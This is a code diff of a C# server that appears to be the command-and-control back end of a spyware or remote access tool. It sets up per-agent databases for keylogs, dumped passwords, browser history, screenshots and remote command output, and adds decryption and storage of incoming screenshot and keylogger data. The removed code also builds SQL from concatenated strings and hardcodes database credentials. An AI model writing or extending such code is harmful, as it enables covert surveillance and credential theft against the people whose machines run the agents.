@@ -4,6 +4,7 @@ using Network;
 using Npgsql;
 using Npgsql.PostgresTypes;
 using Npgsql.Replication.PgOutput.Messages;
+using System.Buffers.Text;
 using System.ComponentModel.Design;
 using System.Data;
 using System.Diagnostics.CodeAnalysis;
@@ -18,391 +19,7 @@ using System.Security.Cryptography.X509Certificates;
 using System.Text;
 using UsingProtobuf;
 using static System.Runtime.InteropServices.JavaScript.JSType;
-
-public static class ManagementDatabaseUsage {
-
-    public static PostgresUsage SetupConnection()
-    {
-        try
-        {
-            return new PostgresUsage("Host=localhost;Username=postgres;Password=postgres;Database=management");
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine(ex.ToString());
-            return null;
-        }
-    }
-
-    public static void SetupConnection(PostgresUsage postgres)
-    {
-        try
-        {
-            postgres = new PostgresUsage("Host=localhost;Username=postgres;Password=postgres;Database=management");
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine(ex.ToString());
-        }
-    }
-    public static void CreateNewUser(PostgresUsage postgres, string username, string password)
-    {
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "INSERT INTO login(username, password) VALUES(@username, @password);";
-            cmd.Parameters.AddWithValue("username", username);
-            cmd.Parameters.AddWithValue("password", password);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("There's a problem in user creation :\n" + ex.ToString());
-        }
-    }
-    public static void DeleteUser(PostgresUsage postgres, string username)
-    {
-        Console.WriteLine("Deleting user: " + username);
-        try
-        {
-            string client_id = GetClientIDByUsername(postgres, username);
-            var reader = postgres.GetOutputFromExecution("SELECT computer_id FROM connected_computer WHERE client_id = '" + client_id + "';");
-            List<string> DatabaseNames = new List<string>();
-            if (reader.HasRows)
-            {
-                DatabaseNames.Add(reader.GetValue(0).ToString());
-                while (reader.Read())
-                {
-                    DatabaseNames.Add(reader.GetValue(0).ToString());
-                }
-            }
-            reader.Close();
-
-            foreach (string dbName in DatabaseNames)
-            {
-                Console.WriteLine("deleting Agent Database: d" + dbName);
-                postgres.ExecuteWithOutOutput("DROP DATABASE IF EXISTS d" + dbName + ";");
-            }
-            postgres.ExecuteWithOutOutput("DELETE FROM connected_computer WHERE client_id = (SELECT client_id FROM login WHERE username = '" + username + "');");
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "DELETE FROM login WHERE username = @username;";
-            cmd.Parameters.AddWithValue("username", username);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("There's a problem in user deletion :\n" + ex.ToString());
-        }
-    }
-
-    public static string GetClientIDByUsername(PostgresUsage postgres, string userName) {
-        var reader = postgres.GetOutputFromExecution("SELECT client_id FROM login WHERE username = '" + userName + "';");
-        string res = reader.GetValue(0).ToString();
-        Console.WriteLine("Client ID for user " + userName + " is: " + res);
-        reader.Close();
-        return res;
-    }
-
-    public static void ConnectClientwithComputer(PostgresUsage postgres, string userName, string computerID) {
-        string clientID = GetClientIDByUsername(postgres, userName);
-        postgres.ExecuteWithOutOutput("INSERT INTO connected_computer(client_id, computer_id) VALUES('" + clientID + "', '" + computerID + "');");
-    }
-}
-
-public static class AgentDatabaseUsage {
-    public static void ClearCommandOutputLog(PostgresUsage postgres) {
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.CommandText = "TRUNCATE TABLE command_output_log";
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("Theres a error in clearing command output log : " + ex.Message);
-        }
-    }
-    public static void InsertCommandOutputToLog(PostgresUsage postgres, int id, string commandOutput) {
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "UPDATE command_output_log SET output = @output WHERE id = @id";
-            cmd.Parameters.AddWithValue("id", id);
-            cmd.Parameters.AddWithValue("output", commandOutput);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("Theres a error in adding command output to table : " + ex.Message);
-        }
-    }
-    public static void InsertCommandToLog(PostgresUsage postgres, int id, string command)
-    {
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "INSERT INTO command_output_log(id,command) VALUES(@id,@command)";
-            cmd.Parameters.AddWithValue("id", id);
-            cmd.Parameters.AddWithValue("command", command);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine($"Parameters: id {id}, command, {command}");
-            Console.WriteLine("Theres a error in adding command to table : " + ex.Message);
-        }
-    }
-
-    public static string GetLastRule(PostgresUsage postgres) {
-        string rules = "";
-        try
-        {
-            var reader = postgres.GetOutputFromExecution("SELECT rules FROM rules ORDER BY received_time DESC LIMIT 1;");
-            if (reader.HasRows)
-            {
-                rules = reader.GetValue(0).ToString();
-            }
-            else
-            {
-                Console.WriteLine("No rules found.");
-            }
-            reader.Close();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("There's a problem in rules reading :\n" + ex.ToString());
-        }
-        return rules;
-    }
-
-    public static void DeleteMessage(PostgresUsage postgres, string message)
-    {
-        Console.WriteLine("Deleting message: " + message);
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "DELETE FROM messages WHERE message = @msg;";
-            cmd.Parameters.AddWithValue("msg", message);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("There's a problem in message deletion :\n" + ex.ToString());
-        }
-    }
-    public static void InsertMessage(PostgresUsage postgres, string message)
-    {
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "INSERT INTO messages(message) VALUES(@msg)";
-            cmd.Parameters.AddWithValue("msg", message);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("There's a problem in message insertion :\n" + ex.ToString());
-        }
-    }
-
-    public static void InsertMessage(PostgresUsage postgres, string condition, string message)
-    {
-        try
-        {
-            NpgsqlCommand cmd = postgres.GetCmdObject();
-            cmd.Parameters.Clear();
-            cmd.CommandText = "INSERT INTO messages(condition,message) VALUES(@conditon,@msg)";
-            cmd.Parameters.AddWithValue("msg", message);
-            cmd.Parameters.AddWithValue("conditon", condition);
-            cmd.ExecuteNonQuery();
-        }
-        catch (Exception ex)
-        {
-            Console.WriteLine("There's a problem in message insertion :\n" + ex.ToString());
-        }
-    }
-
-    public static void PrintAllMessages(PostgresUsage postgres) {
-        try
-        {
-            var reader = postgres.GetOutputFromExecution("SELECT message FROM messages;");
-            if (reader.HasRows)
-            {
-                Console.WriteLine(reader.GetValue(0));
-                while (reader.Read())
-                {
-                    Console.WriteLine(reader.GetValue(0));
-                }
-            }else
-            {
-                Console.WriteLine("No messages found.");
-            }
-            reader.Close();
-        }
-        catch(Exception ex) { 
-            Console.WriteLine("There's a problem in message reading :\n" + ex.ToString());
-        }
-    }
-
-    private static void CreateAgentDatabase(PostgresUsage postgres)
-    {
-        Console.WriteLine("Creating tables for new Agent Database...");
-        postgres.ExecuteWithOutOutput("CREATE TABLE messages (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "condition VARCHAR(50)," +
-                                      "received_time timestamp default current_timestamp," +
-                                      "message TEXT NOT NULL" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE history_dump (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "condition VARCHAR(50)," +
-                                      "site VARCHAR(50) NOT NULL," +
-                                      "browser VARCHAR(20) NOT NULL," +
-                                      "profile VARCHAR(30) NOT NULL," +
-                                      "visit_time timestamp" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE screenshots (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "condition VARCHAR(50)," +
-                                      "received_time timestamp default current_timestamp," +
-                                      "file BYTEA NOT NULL" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE rules (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "rules TEXT NOT NULL," +
-                                      "received_time timestamp default current_timestamp" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE keylog (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "condition VARCHAR(50)," +
-                                      "received_time timestamp default current_timestamp," +
-                                      "key_interval TEXT NOT NULL" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE password_dump (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "site VARCHAR(50) NOT NULL," +
-                                      "username VARCHAR(30) NOT NULL," +
-                                      "password VARCHAR(30) NOT NULL" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE system_info (" +
-                                      "id BIGSERIAL UNIQUE NOT NULL PRIMARY KEY," +
-                                      "process_name VARCHAR(40) NOT NULL," +
-                                      "working_time timestamp NOT NULL," +
-                                      "hostname VARCHAR(40)" +
-                                      ");");
-        postgres.ExecuteWithOutOutput("CREATE TABLE command_output_log (" +
-                                      "id BIGSERIAL NOT NULL UNIQUE," +
-                                      "command TEXT NOT NULL," +
-                                      "output TEXT" +
-                                      ");");
-    }
-    public static PostgresUsage SetupConnection(string database)
-    {
-        try
-        {
-            PostgresUsage postgres = new PostgresUsage($"Host=localhost;Username=postgres;Password=postgres;Database=d{database}");
-            return postgres;
-        }
-        catch (Exception ex)
-        {
-            if (ex.HResult == -2147467259) {
-                Console.WriteLine("No data base Exist");
-                Console.WriteLine("Trying to create new Database for that Agent");
-                PostgresUsage postgres = null;
-                try
-                {
-                    postgres = ManagementDatabaseUsage.SetupConnection();
-                    postgres.ExecuteWithOutOutput($"CREATE DATABASE d{database};");
-                    postgres.CloseAll();
-                    postgres.Reconnect($"Host=localhost;Username=postgres;Password=postgres;Database=d{database}");
-
-                }
-                catch(Exception exFatal)
-                {
-                    if (ex.HResult == -2147467259)
-                    {
-                        Console.WriteLine("Fatal error, There's no management database");
-                        postgres.CloseAll();
-                        return null;
-                    }
-                    else { 
-                        Console.WriteLine(exFatal.ToString());
-                        postgres.CloseAll();
-                        return null;
-                    }
-                }
-                if (postgres != null) {
-                    try
-                    {
-                        CreateAgentDatabase(postgres);
-                        return postgres;
-                    }
-                    catch(Exception exFatal) {
-                        Console.WriteLine(exFatal);
-                        postgres.CloseAll();
-                        return null;
-                    }
-                }
-            }
-        }
-        return null;
-    }
-}
-public class PostgresUsage {
-    private NpgsqlConnection conn;
-    private NpgsqlCommand cmd = new NpgsqlCommand();
-    private NpgsqlDataReader dataReader;
-    public PostgresUsage(string connStr)
-    {
-        conn = new NpgsqlConnection(connStr);
-        SetupCmdAndOpenConn();
-    }
-
-    public PostgresUsage(NpgsqlConnection conn)
-    {
-        this.conn = conn;
-        SetupCmdAndOpenConn();
-    }
-
-    public void Reconnect(string connStr) {
-        conn = new NpgsqlConnection(connStr);
-        SetupCmdAndOpenConn();
-    }
-
-    private void SetupCmdAndOpenConn() {
-        conn.Open();
-        cmd.CommandType = CommandType.Text;
-        cmd.Connection = conn;
-    }
-    public NpgsqlCommand GetCmdObject() {
-        return cmd;
-    }
-    public NpgsqlDataReader GetOutputFromExecution(string SQLCommand)
-    {
-        cmd.CommandText = SQLCommand;
-        dataReader = cmd.ExecuteReader();
-        dataReader.Read();
-        return dataReader;
-    }
-    public void ExecuteWithOutOutput(string SQLCommand)
-    {
-        cmd.CommandText = SQLCommand;
-        cmd.ExecuteNonQuery();
-    }
-    public void CloseAll() {
-        if (dataReader != null)
-        {
-            dataReader.Close();
-        }
-        conn.Close();
-    }
-}
+using PostgresUsageClass;
 
 internal class Program
 {
@@ -556,24 +173,81 @@ internal class Program
         // Placeholder for command output handling logic
         Console.WriteLine("Handling command output...");
     }
+    static int FindBytePattern(byte[] array, byte[] pattern)
+        {
+            for (int i = 0; i <= array.Length - pattern.Length; i++)
+            {
+                bool match = true;
+                for (int j = 0; j < pattern.Length; j++)
+                {
+                    if (array[i + j] != pattern[j])
+                    {
+                        match = false;
+                        break;
+                    }
+                }
+                if (match)
+                    return i;
+            }
+            return -1;
+        }
     public static void HandleProtobufMessage(PostgresUsage postgres, Net net, int size, string protobufType)
     {
         try
         {
             Console.WriteLine($"Size: {size}");
-
+            byte[] endMarker = Encoding.UTF8.GetBytes("<-Brother|");
             int totalDecrypted = 0;
             List<byte> buffer = new List<byte>();
-
+            List<byte> decryptedOutput = new List<byte>();
             // Process chunks
             while (totalDecrypted < size)
             {
-                    byte[] data = net.ReceiveDecryptedMessageToBytes(Protocol.Settings.NetworkSettings.MaxChunkSize);
-                    if (data == null || data.Length == 0)
+                byte[] data = net.ReceiveMessageToBytes(Protocol.Settings.NetworkSettings.MaxChunkSize);
+                if (data == null || data.Length == 0)
+                    break;
+
+                buffer.AddRange(data);
+                while (true)
+                {
+                    
+                    int endPos = FindBytePattern(buffer.ToArray(), endMarker);
+
+                    if (endPos == -1)
                         break;
 
-                    buffer.AddRange(data);
-                    totalDecrypted += data.Length;
+                    endPos += endMarker.Length;
+
+                    // Extract chunk
+                    byte[] completeChunk = buffer.Take(endPos).ToArray();
+                    buffer.RemoveRange(0, endPos);
+
+                    try
+                    {
+                        MessageFormating MF = new MessageFormating();
+                        string chunkStr = Encoding.UTF8.GetString(completeChunk);
+                        if (MF.CheckIfMessageIsValid(chunkStr))
+                        {
+                            string readableChunk = MF.ConvertToReadableMessage(chunkStr);
+                            byte[] decryptedChunk = net.GetSymmetricKey().DecryptWithBase64((readableChunk));
+                            decryptedOutput.AddRange(decryptedChunk);
+                            totalDecrypted += decryptedChunk.Length;
+
+                            if (totalDecrypted % 102400 < decryptedChunk.Length)
+                            {
+                                Console.WriteLine($"Decrypted chunk: {decryptedChunk.Length} bytes, total: {totalDecrypted}/{size}");
+                            }
+                        }
+                    }
+                    catch (Exception ex)
+                    {
+                        Console.WriteLine($"Error decrypting chunk: {ex.Message}");
+                        break;
+                    }
+
+                    if (totalDecrypted >= size)
+                        break;
+                }
                 
                 // Process all complete chunks in buffer
                 
@@ -582,7 +256,7 @@ internal class Program
                     break;
             }
 
-            byte[] outputb = buffer.ToArray();
+            byte[] outputb = decryptedOutput.ToArray();
             Console.WriteLine($"Final decrypted size: {outputb.Length} bytes");
 
             // Process based on type
@@ -601,6 +275,16 @@ internal class Program
                 Console.WriteLine("Condition: " + message.GetCondition());
                 Console.WriteLine("Output: " + message.GetOutput());
                 AgentDatabaseUsage.InsertMessage(postgres, message.GetCondition(), message.GetOutput());
+                break;
+            case "ScreenShotOutput":
+                UsingProtobuf.ScreenShotOutputt screenShot = new ScreenShotOutputt(data);
+                Console.WriteLine("Condition: " + screenShot.GetConditon());
+                AgentDatabaseUsage.InsertScreenShot(postgres, screenShot.GetConditon(), screenShot.GetScreenshotFile());
+                break;
+            case "KeyLoggerOutput":
+                UsingProtobuf.KeyLoggerOutputt keyLogger = new KeyLoggerOutputt(data);
+                Console.WriteLine("Condition: " + keyLogger.GetConditon());
+                AgentDatabaseUsage.InsertKeyLogInterval(postgres, keyLogger.GetConditon(), keyLogger.GetLog());
                 break;
                 default:
                 Console.WriteLine("Unknown Protobuf type: " + protobufType);
@@ -666,7 +350,7 @@ internal class Program
                     else
                     {
                         Console.WriteLine("Client failed to be ready for commands.");
-                        //return;
+                        return;
                     }
                 }
                 else {
